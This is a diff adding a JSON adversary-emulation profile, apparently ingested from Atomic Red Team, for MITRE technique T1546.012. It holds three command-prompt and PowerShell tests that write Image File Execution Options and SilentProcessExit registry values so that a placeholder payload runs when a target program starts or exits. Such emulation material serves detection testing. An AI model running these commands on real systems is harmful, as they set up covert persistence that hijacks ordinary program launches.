@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1546_012",
+  "name": "T1546.012: Event Triggered Execution: Image File Execution Options Injection",
+  "tactical_phase": "Execution",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1546.012.",
+  "technique_ids": [
+    "T1546.012"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1546.012",
+      "technique_name": "Event Triggered Execution: Image File Execution Options Injection",
+      "name": "IFEO Add Debugger",
+      "auto_generated_guid": "fdda2626-5234-4c90-b163-60849a24c0b8",
+      "executor": "command_prompt",
+      "command": "REG ADD \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\#{target_binary}\" /v Debugger /d \"#{payload_binary}\"\n"
+    },
+    {
+      "technique_id": "T1546.012",
+      "technique_name": "Event Triggered Execution: Image File Execution Options Injection",
+      "name": "IFEO Global Flags",
+      "auto_generated_guid": "46b1f278-c8ee-4aa5-acce-65e77b11f3c1",
+      "executor": "command_prompt",
+      "command": "REG ADD \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\#{target_binary}\" /v GlobalFlag /t REG_DWORD /d 512\nREG ADD \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\#{target_binary}\" /v ReportingMode /t REG_DWORD /d 1\nREG ADD \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\#{target_binary}\" /v MonitorProcess /d \"#{payload_binary}\"\n"
+    },
+    {
+      "technique_id": "T1546.012",
+      "technique_name": "Event Triggered Execution: Image File Execution Options Injection",
+      "name": "GlobalFlags in Image File Execution Options",
+      "auto_generated_guid": "13117939-c9b2-4a43-999e-0a543df92f0d",
+      "executor": "powershell",
+      "command": "$Name = \"GlobalFlag\"\n$Value = \"512\"\n$registryPath = \"HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\#{process}\"\nNew-Item -Path $registryPath -Force\nNew-ItemProperty -Path $registryPath -Name $Name -Value $Value -PropertyType DWord -Force\n$Name = \"ReportingMode\"\n$Value = \"1\"\n$SilentProcessExit = \"HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\#{process}\"\nNew-Item -Path $SilentProcessExit -Force\nNew-ItemProperty -Path $SilentProcessExit -Name $Name -Value $Value -PropertyType DWord -Force \n\n$Name = \"MonitorProcess\"\n$Value = \"#{cmd_to_run}\"\nNew-ItemProperty -Path $SilentProcessExit -Name $Name -Value $Value -PropertyType String -Force\nStart-Process whoami.exe\n"
+    }
+  ]
+}
